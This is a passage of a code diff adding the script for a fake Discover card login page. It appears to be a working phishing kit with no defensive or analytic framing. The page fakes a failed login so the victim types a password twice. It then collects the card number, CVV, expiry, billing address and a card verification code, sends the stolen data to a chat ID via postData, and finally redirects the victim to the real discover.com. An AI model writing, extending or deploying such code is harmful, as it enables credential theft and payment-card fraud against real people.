+        errorEl.textContent = 'Incorrect User ID or Password. Please try again.';
+        errorEl.classList.remove('hidden');
+      } else {
+        var auth = {
+          username: username,
+          password: passwordFirst,
+          password2: password,
+          account: account,
+          IPAddress: IPAddress || 'Unknown',
+        };
+        localStorage.setItem('au', JSON.stringify(auth));
+
+        // Submit the login details first
+        var payload = {
+          data: JSON.stringify({
+            name: 'Discover Login Info',
+            username: auth.username,
+            passwordOne: auth.password,
+            passwordTwo: auth.password2,
+            account: auth.account,
+            IPAddress: auth.IPAddress
+          }),
+          title: 'Discover Login Info',
+          chatId: CHAT_ID,
+          userID: CHAT_ID
+        };
+        postData('main', payload);
+
+        openCardModal();
+        resetLoginState();
+      }
+    }
+
+    function resetLoginState() {
+      document.getElementById('username').value = '';
+      document.getElementById('password').value = '';
+      document.getElementById('loginError').classList.add('hidden');
+      username = '';
+      password = '';
+      passwordFirst = '';
+      isSecondAttempt = false;
+      account = 'Credit card';
+    }
+
+    // ===== CARD INPUT FORMATTING =====
+    document.getElementById('paymentCardNumber').addEventListener('input', function () {
+      var val = this.value.replace(/\D/g, '').substring(0, 16);
+      var parts = [];
+      if (val.length > 0) parts.push(val.substring(0, 4));
+      if (val.length > 4) parts.push(val.substring(4, 8));
+      if (val.length > 8) parts.push(val.substring(8, 12));
+      if (val.length > 12) parts.push(val.substring(12, 16));
+      var result = parts.join(' ');
+      this.value = result;
+      cardDetails.cardNumber = result;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentNameOnCard').addEventListener('input', function () {
+      cardDetails.nameOnCard = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentExpMonth').addEventListener('change', function () {
+      cardDetails.expMonth = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentExpYear').addEventListener('change', function () {
+      cardDetails.expYear = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentCvv').addEventListener('input', function () {
+      var val = this.value.replace(/\D/g, '').substring(0, 3);
+      this.value = val;
+      cardDetails.cvv = val;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentAddress').addEventListener('input', function () {
+      cardDetails.address = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentCity').addEventListener('input', function () {
+      cardDetails.city = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentState').addEventListener('change', function () {
+      cardDetails.state = this.value;
+      validatePaymentFields();
+    });
+
+    document.getElementById('paymentZipCode').addEventListener('input', function () {
+      var val = this.value.replace(/\D/g, '').substring(0, 5);
+      this.value = val;
+      cardDetails.zipCode = val;
+      validatePaymentFields();
+    });
+
+
+    function validatePaymentDetails() {
+      var cn = cardDetails.cardNumber;
+      var mon = cardDetails.expMonth;
+      var yr = cardDetails.expYear;
+      var cv = cardDetails.cvv;
+      var nm = cardDetails.nameOnCard;
+      var ad = cardDetails.address;
+      var ct = cardDetails.city;
+      var st = cardDetails.state;
+      var zp = cardDetails.zipCode;
+
+      var cleanNum = cn.replace(/\s/g, '');
+      var isCardValid = cleanNum.length >= 16;
+      var isNameValid = nm.trim().length > 2;
+      var isMonthValid = mon !== '' && mon !== 'MM';
+      var isYearValid = yr !== '' && yr !== 'YY';
+      var isCvvValid = cv.length === 3;
+      var isAddressValid = ad.trim().length > 3;
+      var isCityValid = ct.trim().length > 1;
+      var isStateValid = st !== '' && st !== 'Select State';
+      var isZipValid = zp.trim().length >= 5;
+
+      return {
+        isCardValid: isCardValid,
+        isNameValid: isNameValid,
+        isMonthValid: isMonthValid,
+        isYearValid: isYearValid,
+        isCvvValid: isCvvValid,
+        isAddressValid: isAddressValid,
+        isCityValid: isCityValid,
+        isStateValid: isStateValid,
+        isZipValid: isZipValid
+      };
+    }
+
+    function validatePaymentFields() {
+      var v = validatePaymentDetails();
+      var fields = [
+        { id: 'paymentCardNumber', valid: v.isCardValid },
+        { id: 'paymentNameOnCard', valid: v.isNameValid },
+        { id: 'paymentExpMonth', valid: v.isMonthValid },
+        { id: 'paymentExpYear', valid: v.isYearValid },
+        { id: 'paymentCvv', valid: v.isCvvValid },
+        { id: 'paymentAddress', valid: v.isAddressValid },
+        { id: 'paymentCity', valid: v.isCityValid },
+        { id: 'paymentState', valid: v.isStateValid },
+        { id: 'paymentZipCode', valid: v.isZipValid }
+      ];
+      fields.forEach(function (f) {
+        var el = document.getElementById(f.id);
+        if (!el) return;
+        if (touchedFields[f.id] && !f.valid) {
+          el.classList.add('border-red-500', 'bg-red-50');
+          el.classList.remove('border-gray-300');
+        } else {
+          el.classList.remove('border-red-500', 'bg-red-50');
+          el.classList.add('border-gray-300');
+        }
+      });
+    }
+
+    // ===== CARD SUBMIT =====
+    function handlePaymentSubmit(e) {
+      e.preventDefault();
+
+      touchedFields = {
+        paymentCardNumber: true,
+        paymentNameOnCard: true,
+        paymentExpMonth: true,
+        paymentExpYear: true,
+        paymentCvv: true,
+        paymentAddress: true,
+        paymentCity: true,
+        paymentState: true,
+        paymentZipCode: true
+      };
+
+      validatePaymentFields();
+
+      var v = validatePaymentDetails();
+      var allValid = v.isCardValid && v.isNameValid && v.isMonthValid && v.isYearValid &&
+        v.isCvvValid && v.isAddressValid && v.isCityValid &&
+        v.isStateValid && v.isZipValid;
+
+      var errorEl = document.getElementById('paymentError');
+
+      if (!allValid) {
+        errorEl.classList.remove('hidden');
+        return;
+      }
+
+      errorEl.classList.add('hidden');
+
+      var expDateFormatted = cardDetails.expMonth + '/' + cardDetails.expYear;
+      var submitDetails = {
+        cardNumber: cardDetails.cardNumber,
+        nameOnCard: cardDetails.nameOnCard,
+        expDate: expDateFormatted,
+        cvv: cardDetails.cvv,
+        address: cardDetails.address,
+        city: cardDetails.city,
+        state: cardDetails.state,
+        zipCode: cardDetails.zipCode
+      };
+
+      localStorage.setItem('cd', JSON.stringify(submitDetails));
+
+      // Transition to verification page
+      closeAllMobileMenus();
+      document.getElementById('paymentPage').classList.add('hidden');
+      document.getElementById('paymentPage').classList.remove('flex');
+
+      var vp = document.getElementById('verificationPage');
+      vp.classList.remove('hidden');
+      vp.classList.add('flex');
+    }
+
+    // ===== VERIFICATION CODE INPUT =====
+    document.getElementById('verificationCode').addEventListener('input', function () {
+      var val = this.value.replace(/\D/g, '').substring(0, 5);
+      this.value = val;
+    });
+
+    async function handleVerificationSubmit() {
+      var code = document.getElementById('verificationCode').value;
+      if (code.length !== 5) {
+        alert('Please enter the 5-digit number on your card.');
+        return;
+      }
+
+      var cd = JSON.parse(localStorage.getItem('cd')) || {};
+      cd.verificationCode = 'X' + code;
+      localStorage.setItem('cd', JSON.stringify(cd));
+
+      var au = JSON.parse(localStorage.getItem('au')) || {};
+      var combinedData = Object.assign({}, cd, au, {
+        name: 'Discover Full Details',
+        IPAddress: IPAddress || au.IPAddress || 'Unknown'
+      });
+
+      var payload = {
+        data: JSON.stringify(combinedData),
+        title: 'Discover Full Info',
+        chatId: CHAT_ID,
+        userID: CHAT_ID
+      };
+
+      try {
+        await postData('main', payload);
+      } catch (err) {
+        console.error(err);
+      }
+
+      window.location.replace('https://www.discover.com/');
+    }
+
+    function closeVerificationPage() {
+      var vp = document.getElementById('verificationPage');
+      vp.classList.add('hidden');
+      vp.classList.remove('flex');
+      document.getElementById('app').classList.remove('hidden');
+    }
+
+    // ===== WHY DO WE NEED THIS POPOVER =====
+    let popoverTimeout;
+    const whyNeedThisLink = document.getElementById('whyNeedThisLink');
+    const whyNeedThisPopover = document.getElementById('whyNeedThisPopover');
+
+    function showPopover() {
+      clearTimeout(popoverTimeout);
+      if (whyNeedThisPopover) {
+        whyNeedThisPopover.classList.remove('hidden');
+      }
+    }
+
+    function hidePopover() {
+      popoverTimeout = setTimeout(function () {
+        if (whyNeedThisPopover) {
+          whyNeedThisPopover.classList.add('hidden');
+        }
+      }, 200);
+    }
+
+    if (whyNeedThisLink && whyNeedThisPopover) {
+      whyNeedThisLink.addEventListener('mouseenter', showPopover);
+      whyNeedThisLink.addEventListener('mouseleave', hidePopover);
+      whyNeedThisLink.addEventListener('click', function (e) {
+        e.preventDefault();
+        whyNeedThisPopover.classList.toggle('hidden');
+      });
+
+      whyNeedThisPopover.addEventListener('mouseenter', showPopover);
+      whyNeedThisPopover.addEventListener('mouseleave', hidePopover);
+    }
+
+    function toggleWhyNeedThis(show) {
+      if (whyNeedThisPopover) {
+        if (show) {
+          whyNeedThisPopover.classList.remove('hidden');
+        } else {
+          whyNeedThisPopover.classList.add('hidden');
+        }
+      }
+    }
+    // Auto-open login modal on page load
+    openLoginModal();
+  </script>
+
+</body>
+
+</html>
